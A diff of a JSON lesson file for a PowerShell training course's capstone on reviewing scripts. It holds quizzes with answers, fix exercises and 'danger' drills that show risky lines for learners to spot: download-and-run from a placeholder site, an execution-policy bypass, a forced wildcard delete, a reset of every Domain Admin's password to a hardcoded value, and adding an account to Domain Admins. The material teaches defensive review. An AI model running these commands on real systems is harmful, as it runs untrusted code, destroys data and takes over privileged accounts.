@@ -1,369 +1,381 @@
 {
- "id": "s13",
- "number": 13,
- "part": "C",
- "live": false,
- "labOnly": true,
- "title": "Capstone: script review",
- "summary": "Review whole scripts the way you would at work, using everything from the course. Read and predict here; practice only on a lab or test system.",
- "lessons": [
-  {
-   "id": "s13-l1",
-   "title": "How to review any script",
-   "steps": [
+  "id": "s13",
+  "number": 13,
+  "part": "C",
+  "live": false,
+  "labOnly": true,
+  "title": "Capstone: script review",
+  "summary": "Review whole scripts the way you would at work, using everything from the course. Read and predict here; practice only on a lab or test system.",
+  "lessons": [
     {
-     "type": "warning",
-     "md": "**This cannot be practiced in the app. Practice only on a lab or test system, never on a client's.**\n\nThe capstone puts everything together: you review whole scripts the way you would before running one at work.",
-     "source": "brief"
+      "id": "s13-l1",
+      "title": "How to review any script",
+      "steps": [
+        {
+          "type": "warning",
+          "md": "**This cannot be practiced in the app. Practice only on a lab or test system, never on a client's.**\n\nThe capstone puts everything together: you review whole scripts the way you would before running one at work.",
+          "source": "brief"
+        },
+        {
+          "type": "text",
+          "title": "Five questions",
+          "md": "Before you run a script, answer these:\n\n1. **What does it change?** Find every verb that is not Get-: Remove, Set, Stop, Add, Disable, Invoke.\n2. **How much?** Wildcards, `-Recurse`, loops, lists of PCs or users, `Invoke-Command` to many computers.\n3. **Can I preview it?** Does every change support `-WhatIf`, and did I run it?\n4. **What does it trust?** Downloads, `Invoke-Expression`, CSV files, passwords in the text.\n5. **What if it fails?** `SilentlyContinue`, empty `catch { }`, no output saying what happened.",
+          "source": "app"
+        },
+        {
+          "type": "idea",
+          "title": "Review like a building inspector",
+          "md": "A building inspector doesn't read every brick; they look for the few things that can hurt people: wiring, exits, load-bearing walls. A script review works the same way. You don't need to understand every line, you need to find **what changes things**: the verbs that aren't `Get-`, anything with a wildcard or `-Recurse`, any list of PCs or users.\n\nThen you ask the five questions in order, and the answer to each one is either \"fine\" or \"stop and ask\". The red flags are the cracked beams: if you see one, the script doesn't run until you understand it.\n\n**Memory trick:** *find the verbs, count the targets, preview, then run on a test machine.*",
+          "source": "app"
+        },
+        {
+          "type": "text",
+          "title": "Red flags from this course",
+          "md": "- `Remove-Item ... -Recurse -Force` on a broad path or a system folder\n- `Set-ExecutionPolicy Bypass`, `Invoke-Expression`, download-and-run\n- `-Confirm:$false` with no -WhatIf run first\n- Passwords in the script\n- Bulk password resets; adding accounts to privileged groups\n- Turning off security tools; mailbox forwarding to outside addresses",
+          "source": "brief"
+        },
+        {
+          "type": "predict",
+          "title": "First question",
+          "md": "A script's only lines are `Get-Service`, `Get-WinEvent` and `Select-Object`. What does it change?",
+          "code": "Get-Service | Select-Object Name, Status",
+          "options": [
+            "Nothing: every verb is Get or a pipeline cmdlet that only shapes output",
+            "The services",
+            "The event log"
+          ],
+          "answer": 0,
+          "explain": "Get- cmdlets read. Select-Object, Sort-Object and Format- only shape output. Look for the other verbs.",
+          "source": "app"
+        }
+      ]
     },
     {
-     "type": "text",
-     "title": "Five questions",
-     "md": "Before you run a script, answer these:\n\n1. **What does it change?** Find every verb that is not Get-: Remove, Set, Stop, Add, Disable, Invoke.\n2. **How much?** Wildcards, `-Recurse`, loops, lists of PCs or users, `Invoke-Command` to many computers.\n3. **Can I preview it?** Does every change support `-WhatIf`, and did I run it?\n4. **What does it trust?** Downloads, `Invoke-Expression`, CSV files, passwords in the text.\n5. **What if it fails?** `SilentlyContinue`, empty `catch { }`, no output saying what happened.",
-     "source": "app"
-    },
-    {
-     "type": "text",
-     "title": "Red flags from this course",
-     "md": "- `Remove-Item ... -Recurse -Force` on a broad path or a system folder\n- `Set-ExecutionPolicy Bypass`, `Invoke-Expression`, download-and-run\n- `-Confirm:$false` with no -WhatIf run first\n- Passwords in the script\n- Bulk password resets; adding accounts to privileged groups\n- Turning off security tools; mailbox forwarding to outside addresses",
-     "source": "brief"
-    },
-    {
-     "type": "predict",
-     "title": "First question",
-     "md": "A script's only lines are `Get-Service`, `Get-WinEvent` and `Select-Object`. What does it change?",
-     "code": "Get-Service | Select-Object Name, Status",
-     "options": [
-      "Nothing: every verb is Get or a pipeline cmdlet that only shapes output",
-      "The services",
-      "The event log"
-     ],
-     "answer": 0,
-     "explain": "Get- cmdlets read. Select-Object, Sort-Object and Format- only shape output. Look for the other verbs.",
-     "source": "app"
+      "id": "s13-l2",
+      "title": "5.1 or 7?",
+      "steps": [
+        {
+          "type": "text",
+          "title": "Which PowerShell is this script for?",
+          "md": "Clues that a script was written for Windows PowerShell 5.1:\n\n- `Get-WmiObject` (removed in 7: use `Get-CimInstance`)\n- `Get-EventLog` (removed in 7: use `Get-WinEvent`)\n- `Connect-MsolService` or `Connect-AzureAD` (deprecated: use Microsoft Graph)\n- `Export-Csv -NoTypeInformation` (needed in 5.1, harmless in 7)",
+          "source": "brief"
+        },
+        {
+          "type": "idea",
+          "title": "Dialects, not different languages",
+          "md": "5.1 and 7 are like two **dialects** of the same language. Most sentences work in both, but a few words belong to one dialect only. Seeing `Get-WmiObject` or `Connect-MsolService` in a script is hearing an old-fashioned word: it tells you which dialect the author spoke, and so which PowerShell the script was written for.\n\nSince both are installed side by side, the practical habit is to ask *which one is going to run this?* before you troubleshoot an error.\n\n**Memory trick:** *old words give away the dialect, and `pwsh` is 7, `powershell` is 5.1.*",
+          "source": "app"
+        },
+        {
+          "type": "text",
+          "title": "Both are installed",
+          "md": "`pwsh.exe` (7) and `powershell.exe` (5.1) run side by side. Know which one your terminal, your RMM or your scheduled task uses.",
+          "source": "brief"
+        },
+        {
+          "type": "text",
+          "title": "Course recap",
+          "md": "- Part A: cmdlets, help, -WhatIf, the file system, objects and the pipeline, filtering and formatting\n- Part B: logic, loops, functions, errors, files and data\n- Part C: event logs and CIM, networking, remoting and RMM, AD and Microsoft 365\n- Always: read it, preview it, test it on a lab PC",
+          "source": "app"
+        }
+      ]
     }
-   ]
-  },
-  {
-   "id": "s13-l2",
-   "title": "5.1 or 7?",
-   "steps": [
-    {
-     "type": "text",
-     "title": "Which PowerShell is this script for?",
-     "md": "Clues that a script was written for Windows PowerShell 5.1:\n\n- `Get-WmiObject` (removed in 7: use `Get-CimInstance`)\n- `Get-EventLog` (removed in 7: use `Get-WinEvent`)\n- `Connect-MsolService` or `Connect-AzureAD` (deprecated: use Microsoft Graph)\n- `Export-Csv -NoTypeInformation` (needed in 5.1, harmless in 7)",
-     "source": "brief"
-    },
-    {
-     "type": "text",
-     "title": "Both are installed",
-     "md": "`pwsh.exe` (7) and `powershell.exe` (5.1) run side by side. Know which one your terminal, your RMM or your scheduled task uses.",
-     "source": "brief"
-    },
-    {
-     "type": "text",
-     "title": "Course recap",
-     "md": "- Part A: cmdlets, help, -WhatIf, the file system, objects and the pipeline, filtering and formatting\n- Part B: logic, loops, functions, errors, files and data\n- Part C: event logs and CIM, networking, remoting and RMM, AD and Microsoft 365\n- Always: read it, preview it, test it on a lab PC",
-     "source": "app"
-    }
-   ]
-  }
- ],
- "quiz": [
-  {
-   "id": "s13-q1",
-   "q": "Which line in a script deserves the closest look?",
-   "options": [
-    "`Get-ChildItem C:\\Users -Directory | ForEach-Object { Remove-Item $_.FullName -Recurse -Force }`",
-    "`Get-Service | Sort-Object Status`",
-    "`Get-WinEvent -LogName System -MaxEvents 10`"
-   ],
-   "answer": 0,
-   "explain": "It deletes every profile folder, recursively, with -Force.",
-   "source": "brief"
-  },
-  {
-   "id": "s13-q2",
-   "q": "A script works in 5.1 but in 7 says \"Get-WmiObject is not recognized\". Fix?",
-   "options": [
-    "Use Get-CimInstance",
-    "Install Get-WmiObject from the internet",
-    "Run it with -Force"
-   ],
-   "answer": 0,
-   "explain": "WMI v1 cmdlets were removed in 7.",
-   "source": "brief"
-  },
-  {
-   "id": "s13-q3",
-   "q": "What is the safest way to test a script that deletes files?",
-   "options": [
-    "Run it with -WhatIf on a lab PC first",
-    "Run it on the user's PC with -Confirm:$false",
-    "Run it twice"
-   ],
-   "answer": 0,
-   "explain": "Preview, on a test system.",
-   "source": "brief"
-  },
-  {
-   "id": "s13-q4",
-   "q": "`try { Remove-Item $path } catch { }`. What is wrong?",
-   "options": [
-    "Errors are swallowed: no -ErrorAction Stop, and the catch is empty",
-    "Nothing",
-    "Remove-Item cannot be in try"
-   ],
-   "answer": 0,
-   "explain": "Non-terminating errors skip catch, and an empty catch hides the rest.",
-   "source": "golden:b07-try-nonterm"
-  },
-  {
-   "id": "s13-q5",
-   "q": "Which is a red flag in any script?",
-   "options": [
-    "`Invoke-Expression (Invoke-RestMethod 'https://...')`",
-    "`Get-Help Get-Service`",
-    "`Test-Path C:\\Logs`"
-   ],
-   "answer": 0,
-   "explain": "It downloads code and runs it unread.",
-   "source": "docs:MicrosoftDocs/PowerShell-Docs/reference/7.5/Microsoft.PowerShell.Utility/Invoke-Expression.md"
-  },
-  {
-   "id": "s13-q6",
-   "q": "An Import-Csv filter is `Where-Object { $_.Enabled }`. What is the risk?",
-   "options": [
-    "Every row with any text passes, even \"False\"",
-    "It is too slow",
-    "It only reads the first row"
-   ],
-   "answer": 0,
-   "explain": "CSV values are strings.",
-   "source": "golden:b08-false-string"
-  }
- ],
- "exercises": [
-  {
-   "id": "s13-x1",
-   "type": "order",
-   "title": "Script review checklist",
-   "xp": 40,
-   "ticket": "Put the review steps in the order you would do them.",
-   "steps": [
-    "Read the whole script and list every line that changes something",
-    "Check how many items each change hits (wildcards, loops, PC lists)",
-    "Run it with -WhatIf on a lab PC",
-    "Fix what you found, then test again on the lab PC",
-    "Get approval, then run it for real"
-   ],
-   "explain": "Read, measure the blast radius, preview, fix, then approval and the real run.",
-   "hints": [
-    "You cannot preview what you have not read.",
-    "Approval and the real run come last."
-   ],
-   "source": "app",
-   "code": false
-  },
-  {
-   "id": "s13-x2",
-   "type": "fix",
-   "title": "Cleanup that lies",
-   "xp": 40,
-   "ticket": "This cleanup script reports success even when the delete fails. Find the broken line.",
-   "lines": [
-    "$path = 'C:\\Temp\\old'",
-    "Remove-Item $path -Recurse -ErrorAction SilentlyContinue",
-    "'Cleanup complete'"
-   ],
-   "broken": 1,
-   "fixes": [
-    "try { Remove-Item $path -Recurse -ErrorAction Stop } catch { \"Cleanup failed: $($_.Exception.Message)\"; return }",
-    "Remove-Item $path -Recurse -Force -ErrorAction SilentlyContinue",
-    "Remove-Item $path -Recurse -Confirm:$false"
-   ],
-   "answer": 0,
-   "explain": "Make the failure terminating, catch it, report it, and stop before claiming success.",
-   "hints": [
-    "Which -ErrorAction value hides failures?",
-    "try/catch needs a terminating error."
-   ],
-   "source": "golden:b07-try"
-  }
- ],
- "boss": {
-  "id": "s13-boss",
-  "type": "review",
-  "title": "The onboarding script",
-  "xp": 150,
-  "source": "brief",
-  "ticket": "**From:** Your team lead\n\n\"Last review before we let you loose: this onboarding script came from a vendor. Find everything wrong with it.\"",
-  "stages": [
-   {
-    "type": "fix",
-    "prompt": "Part 1: the first line.",
-    "lines": [
-     "Set-ExecutionPolicy Bypass -Scope LocalMachine -Force",
-     "Import-Csv C:\\HR\\starters.csv"
-    ],
-    "broken": 0,
-    "fixes": [
-     "# (remove it: the script should not switch off script checks for every user)",
-     "Set-ExecutionPolicy Unrestricted -Scope LocalMachine -Force",
-     "Set-ExecutionPolicy Bypass -Force"
-    ],
-    "answer": 0,
-    "explain": "Bypass blocks nothing and warns about nothing, and LocalMachine applies it to every user of the PC."
-   },
-   {
-    "type": "fix",
-    "prompt": "Part 2: the filter.",
-    "lines": [
-     "$rows = Import-Csv C:\\HR\\starters.csv",
-     "$new = $rows | Where-Object { $_.Approved }"
-    ],
-    "broken": 1,
-    "fixes": [
-     "$new = $rows | Where-Object { $_.Approved -eq 'Yes' }",
-     "$new = $rows | Where-Object Approved",
-     "$new = $rows | Where-Object { $_.Approved -eq $true }"
-    ],
-    "answer": 0,
-    "explain": "CSV values are strings: \"No\" is non-empty and counts as true. Compare with the text explicitly."
-   },
-   {
-    "type": "fix",
-    "prompt": "Part 3: the error handling.",
-    "lines": [
-     "foreach ($r in $new) {",
-     "  try { New-Item \"C:\\Home\\$($r.User)\" -ItemType Directory } catch { }",
-     "}"
-    ],
-    "broken": 1,
-    "fixes": [
-     "  try { New-Item \"C:\\Home\\$($r.User)\" -ItemType Directory -ErrorAction Stop } catch { \"Failed for $($r.User): $($_.Exception.Message)\" }",
-     "  New-Item \"C:\\Home\\$($r.User)\" -ItemType Directory -ErrorAction SilentlyContinue",
-     "  try { New-Item \"C:\\Home\\$($r.User)\" -ItemType Directory -Force } catch { }"
-    ],
-    "answer": 0,
-    "explain": "-ErrorAction Stop makes errors catchable, and the catch reports which user failed."
-   },
-   {
-    "type": "order",
-    "prompt": "Part 4: the rollout.",
-    "steps": [
-     "Remove the Bypass line and fix the filter and the error handling",
-     "Run it with -WhatIf on a lab PC with a test CSV",
-     "Run it for real on the lab PC and check the results",
-     "Get approval and run it for the real starters"
-    ],
-    "explain": "Fix, preview, test, approve, run."
-   }
   ],
-  "hints": [
-   "Part 1: what does Bypass do, and for whom?",
-   "Part 2: what type is every CSV value?"
+  "quiz": [
+    {
+      "id": "s13-q1",
+      "q": "Which line in a script deserves the closest look?",
+      "options": [
+        "`Get-ChildItem C:\\Users -Directory | ForEach-Object { Remove-Item $_.FullName -Recurse -Force }`",
+        "`Get-Service | Sort-Object Status`",
+        "`Get-WinEvent -LogName System -MaxEvents 10`"
+      ],
+      "answer": 0,
+      "explain": "It deletes every profile folder, recursively, with -Force.",
+      "source": "brief"
+    },
+    {
+      "id": "s13-q2",
+      "q": "A script works in 5.1 but in 7 says \"Get-WmiObject is not recognized\". Fix?",
+      "options": [
+        "Use Get-CimInstance",
+        "Install Get-WmiObject from the internet",
+        "Run it with -Force"
+      ],
+      "answer": 0,
+      "explain": "WMI v1 cmdlets were removed in 7.",
+      "source": "brief"
+    },
+    {
+      "id": "s13-q3",
+      "q": "What is the safest way to test a script that deletes files?",
+      "options": [
+        "Run it with -WhatIf on a lab PC first",
+        "Run it on the user's PC with -Confirm:$false",
+        "Run it twice"
+      ],
+      "answer": 0,
+      "explain": "Preview, on a test system.",
+      "source": "brief"
+    },
+    {
+      "id": "s13-q4",
+      "q": "`try { Remove-Item $path } catch { }`. What is wrong?",
+      "options": [
+        "Errors are swallowed: no -ErrorAction Stop, and the catch is empty",
+        "Nothing",
+        "Remove-Item cannot be in try"
+      ],
+      "answer": 0,
+      "explain": "Non-terminating errors skip catch, and an empty catch hides the rest.",
+      "source": "golden:b07-try-nonterm"
+    },
+    {
+      "id": "s13-q5",
+      "q": "Which is a red flag in any script?",
+      "options": [
+        "`Invoke-Expression (Invoke-RestMethod 'https://...')`",
+        "`Get-Help Get-Service`",
+        "`Test-Path C:\\Logs`"
+      ],
+      "answer": 0,
+      "explain": "It downloads code and runs it unread.",
+      "source": "docs:MicrosoftDocs/PowerShell-Docs/reference/7.5/Microsoft.PowerShell.Utility/Invoke-Expression.md"
+    },
+    {
+      "id": "s13-q6",
+      "q": "An Import-Csv filter is `Where-Object { $_.Enabled }`. What is the risk?",
+      "options": [
+        "Every row with any text passes, even \"False\"",
+        "It is too slow",
+        "It only reads the first row"
+      ],
+      "answer": 0,
+      "explain": "CSV values are strings.",
+      "source": "golden:b08-false-string"
+    }
   ],
-  "explain": "That is the whole course in one script: execution policy, CSV types, error handling and a careful rollout."
- },
- "danger": [
-  {
-   "id": "s13-d1",
-   "title": "The \"all-in-one fix\"",
-   "xp": 40,
-   "source": "brief",
-   "intro": "A script from a support forum promising to \"fix everything\". Which lines are risky?",
-   "takeaway": "Execution policy changes, download-and-run and unpreviewed deletes in one script: do not run it. Report it.",
-   "lines": [
+  "exercises": [
     {
-     "code": "Set-ExecutionPolicy Bypass -Scope LocalMachine -Force",
-     "risk": "high",
-     "why": "Bypass: \"nothing is blocked and there are no warnings or prompts\", for every user of the PC.",
-     "q": {
-      "q": "Who is affected?",
-      "options": [
-       "Every user of the PC",
-       "Only this script",
-       "Only administrators"
+      "id": "s13-x1",
+      "type": "order",
+      "title": "Script review checklist",
+      "xp": 40,
+      "ticket": "Put the review steps in the order you would do them.",
+      "steps": [
+        "Read the whole script and list every line that changes something",
+        "Check how many items each change hits (wildcards, loops, PC lists)",
+        "Run it with -WhatIf on a lab PC",
+        "Fix what you found, then test again on the lab PC",
+        "Get approval, then run it for real"
       ],
-      "answer": 0
-     }
+      "explain": "Read, measure the blast radius, preview, fix, then approval and the real run.",
+      "hints": [
+        "You cannot preview what you have not read.",
+        "Approval and the real run come last."
+      ],
+      "source": "app",
+      "code": false
     },
     {
-     "code": "Invoke-Expression (Invoke-RestMethod 'https://fix-all.example/run.ps1')",
-     "risk": "high",
-     "why": "**Download-and-run**: whatever the website serves is run as PowerShell code, unread.",
-     "q": {
-      "q": "What runs here?",
-      "options": [
-       "Whatever the website returns, as PowerShell code",
-       "A signed Microsoft update",
-       "Nothing until you approve it"
+      "id": "s13-x2",
+      "type": "fix",
+      "title": "Cleanup that lies",
+      "xp": 40,
+      "ticket": "This cleanup script reports success even when the delete fails. Find the broken line.",
+      "lines": [
+        "$path = 'C:\\Temp\\old'",
+        "Remove-Item $path -Recurse -ErrorAction SilentlyContinue",
+        "'Cleanup complete'"
       ],
-      "answer": 0
-     }
-    },
-    {
-     "code": "Get-ChildItem C:\\Windows\\Temp\\* | Remove-Item -Recurse -Force -Confirm:$false",
-     "risk": "medium",
-     "why": "A wildcard delete in a system folder with -Recurse -Force, and the confirmation turned off, with no -WhatIf preview first.",
-     "q": {
-      "q": "What is missing before this runs?",
-      "options": [
-       "A -WhatIf preview",
-       "A reboot",
-       "Nothing: -Confirm:$false makes it safe"
+      "broken": 1,
+      "fixes": [
+        "try { Remove-Item $path -Recurse -ErrorAction Stop } catch { \"Cleanup failed: $($_.Exception.Message)\"; return }",
+        "Remove-Item $path -Recurse -Force -ErrorAction SilentlyContinue",
+        "Remove-Item $path -Recurse -Confirm:$false"
       ],
-      "answer": 0
-     }
-    },
-    {
-     "code": "Get-Service | Where-Object StartType -eq Automatic | Select-Object Name, Status",
-     "why": "Only lists services."
+      "answer": 0,
+      "explain": "Make the failure terminating, catch it, report it, and stop before claiming success.",
+      "hints": [
+        "Which -ErrorAction value hides failures?",
+        "try/catch needs a terminating error."
+      ],
+      "source": "golden:b07-try"
     }
-   ]
+  ],
+  "boss": {
+    "id": "s13-boss",
+    "type": "review",
+    "title": "The onboarding script",
+    "xp": 150,
+    "source": "brief",
+    "ticket": "**From:** Your team lead\n\n\"Last review before we let you loose: this onboarding script came from a vendor. Find everything wrong with it.\"",
+    "stages": [
+      {
+        "type": "fix",
+        "prompt": "Part 1: the first line.",
+        "lines": [
+          "Set-ExecutionPolicy Bypass -Scope LocalMachine -Force",
+          "Import-Csv C:\\HR\\starters.csv"
+        ],
+        "broken": 0,
+        "fixes": [
+          "# (remove it: the script should not switch off script checks for every user)",
+          "Set-ExecutionPolicy Unrestricted -Scope LocalMachine -Force",
+          "Set-ExecutionPolicy Bypass -Force"
+        ],
+        "answer": 0,
+        "explain": "Bypass blocks nothing and warns about nothing, and LocalMachine applies it to every user of the PC."
+      },
+      {
+        "type": "fix",
+        "prompt": "Part 2: the filter.",
+        "lines": [
+          "$rows = Import-Csv C:\\HR\\starters.csv",
+          "$new = $rows | Where-Object { $_.Approved }"
+        ],
+        "broken": 1,
+        "fixes": [
+          "$new = $rows | Where-Object { $_.Approved -eq 'Yes' }",
+          "$new = $rows | Where-Object Approved",
+          "$new = $rows | Where-Object { $_.Approved -eq $true }"
+        ],
+        "answer": 0,
+        "explain": "CSV values are strings: \"No\" is non-empty and counts as true. Compare with the text explicitly."
+      },
+      {
+        "type": "fix",
+        "prompt": "Part 3: the error handling.",
+        "lines": [
+          "foreach ($r in $new) {",
+          "  try { New-Item \"C:\\Home\\$($r.User)\" -ItemType Directory } catch { }",
+          "}"
+        ],
+        "broken": 1,
+        "fixes": [
+          "  try { New-Item \"C:\\Home\\$($r.User)\" -ItemType Directory -ErrorAction Stop } catch { \"Failed for $($r.User): $($_.Exception.Message)\" }",
+          "  New-Item \"C:\\Home\\$($r.User)\" -ItemType Directory -ErrorAction SilentlyContinue",
+          "  try { New-Item \"C:\\Home\\$($r.User)\" -ItemType Directory -Force } catch { }"
+        ],
+        "answer": 0,
+        "explain": "-ErrorAction Stop makes errors catchable, and the catch reports which user failed."
+      },
+      {
+        "type": "order",
+        "prompt": "Part 4: the rollout.",
+        "steps": [
+          "Remove the Bypass line and fix the filter and the error handling",
+          "Run it with -WhatIf on a lab PC with a test CSV",
+          "Run it for real on the lab PC and check the results",
+          "Get approval and run it for the real starters"
+        ],
+        "explain": "Fix, preview, test, approve, run."
+      }
+    ],
+    "hints": [
+      "Part 1: what does Bypass do, and for whom?",
+      "Part 2: what type is every CSV value?"
+    ],
+    "explain": "That is the whole course in one script: execution policy, CSV types, error handling and a careful rollout."
   },
-  {
-   "id": "s13-d2",
-   "title": "Offboarding script",
-   "xp": 40,
-   "intro": "A script to \"clean up after a leaver\". Which lines are risky?",
-   "takeaway": "Offboarding changes one person's access. Anything touching other accounts or privileged groups is wrong, however it is labeled.",
-   "lines": [
+  "danger": [
     {
-     "code": "$u = Get-ADUser -Identity leaver01",
-     "why": "Only looks the user up."
+      "id": "s13-d1",
+      "title": "The \"all-in-one fix\"",
+      "xp": 40,
+      "source": "brief",
+      "intro": "A script from a support forum promising to \"fix everything\". Which lines are risky?",
+      "takeaway": "Execution policy changes, download-and-run and unpreviewed deletes in one script: do not run it. Report it.",
+      "lines": [
+        {
+          "code": "Set-ExecutionPolicy Bypass -Scope LocalMachine -Force",
+          "risk": "high",
+          "why": "Bypass: \"nothing is blocked and there are no warnings or prompts\", for every user of the PC.",
+          "q": {
+            "q": "Who is affected?",
+            "options": [
+              "Every user of the PC",
+              "Only this script",
+              "Only administrators"
+            ],
+            "answer": 0
+          }
+        },
+        {
+          "code": "Invoke-Expression (Invoke-RestMethod 'https://fix-all.example/run.ps1')",
+          "risk": "high",
+          "why": "**Download-and-run**: whatever the website serves is run as PowerShell code, unread.",
+          "q": {
+            "q": "What runs here?",
+            "options": [
+              "Whatever the website returns, as PowerShell code",
+              "A signed Microsoft update",
+              "Nothing until you approve it"
+            ],
+            "answer": 0
+          }
+        },
+        {
+          "code": "Get-ChildItem C:\\Windows\\Temp\\* | Remove-Item -Recurse -Force -Confirm:$false",
+          "risk": "medium",
+          "why": "A wildcard delete in a system folder with -Recurse -Force, and the confirmation turned off, with no -WhatIf preview first.",
+          "q": {
+            "q": "What is missing before this runs?",
+            "options": [
+              "A -WhatIf preview",
+              "A reboot",
+              "Nothing: -Confirm:$false makes it safe"
+            ],
+            "answer": 0
+          }
+        },
+        {
+          "code": "Get-Service | Where-Object StartType -eq Automatic | Select-Object Name, Status",
+          "why": "Only lists services."
+        }
+      ]
     },
     {
-     "code": "Get-ADGroupMember -Identity 'Domain Admins' | Set-ADAccountPassword -Reset -NewPassword (ConvertTo-SecureString 'Temp123!' -AsPlainText -Force)",
-     "risk": "high",
-     "why": "Resets the password of **every Domain Admin**, not the leaver, to one plain-text password written in the script.",
-     "q": {
-      "q": "Whose passwords change?",
-      "options": [
-       "Every member of Domain Admins",
-       "Only the leaver",
-       "Nobody: -Reset only checks"
+      "id": "s13-d2",
+      "title": "Offboarding script",
+      "xp": 40,
+      "intro": "A script to \"clean up after a leaver\". Which lines are risky?",
+      "takeaway": "Offboarding changes one person's access. Anything touching other accounts or privileged groups is wrong, however it is labeled.",
+      "lines": [
+        {
+          "code": "$u = Get-ADUser -Identity leaver01",
+          "why": "Only looks the user up."
+        },
+        {
+          "code": "Get-ADGroupMember -Identity 'Domain Admins' | Set-ADAccountPassword -Reset -NewPassword (ConvertTo-SecureString 'Temp123!' -AsPlainText -Force)",
+          "risk": "high",
+          "why": "Resets the password of **every Domain Admin**, not the leaver, to one plain-text password written in the script.",
+          "q": {
+            "q": "Whose passwords change?",
+            "options": [
+              "Every member of Domain Admins",
+              "Only the leaver",
+              "Nobody: -Reset only checks"
+            ],
+            "answer": 0
+          }
+        },
+        {
+          "code": "Add-ADGroupMember -Identity 'Domain Admins' -Members helpdesk01",
+          "risk": "high",
+          "why": "Adds a help desk account to a **privileged group** as part of offboarding someone else.",
+          "q": {
+            "q": "What does this line change?",
+            "options": [
+              "It gives helpdesk01 Domain Admin rights",
+              "It removes the leaver from Domain Admins",
+              "Nothing"
+            ],
+            "answer": 0
+          }
+        }
       ],
-      "answer": 0
-     }
-    },
-    {
-     "code": "Add-ADGroupMember -Identity 'Domain Admins' -Members helpdesk01",
-     "risk": "high",
-     "why": "Adds a help desk account to a **privileged group** as part of offboarding someone else.",
-     "q": {
-      "q": "What does this line change?",
-      "options": [
-       "It gives helpdesk01 Domain Admin rights",
-       "It removes the leaver from Domain Admins",
-       "Nothing"
-      ],
-      "answer": 0
-     }
+      "source": "docs:MicrosoftDocs/learn/learn-pr/wwl-azure/manage-active-directory-domain-services-use-powershell-cmdlets/includes/2-manage-user-accounts-powershell.md | Manage user accounts with PowerShell (Learn training) + MicrosoftDocs/entra-docs/docs/architecture/service-accounts-computer.md | Secure computer accounts + MicrosoftDocs/windowsserverdocs/WindowsServerDocs/storage/work-folders/deploy-work-folders.md | Deploy Work Folders + MicrosoftDocs/entra-docs/docs/identity/users/users-revoke-access.md | Revoke user access in Microsoft Entra ID + MicrosoftDocs/SupportArticles-docs/support/sql/database-engine/startup-shutdown/gmsa-setup-upgrade-failures.md | gMSA setup and upgrade failures"
     }
-   ],
-   "source": "docs:MicrosoftDocs/learn/learn-pr/wwl-azure/manage-active-directory-domain-services-use-powershell-cmdlets/includes/2-manage-user-accounts-powershell.md | Manage user accounts with PowerShell (Learn training) + MicrosoftDocs/entra-docs/docs/architecture/service-accounts-computer.md | Secure computer accounts + MicrosoftDocs/windowsserverdocs/WindowsServerDocs/storage/work-folders/deploy-work-folders.md | Deploy Work Folders + MicrosoftDocs/entra-docs/docs/identity/users/users-revoke-access.md | Revoke user access in Microsoft Entra ID + MicrosoftDocs/SupportArticles-docs/support/sql/database-engine/startup-shutdown/gmsa-setup-upgrade-failures.md | gMSA setup and upgrade failures"
-  }
- ]
+  ]
 }
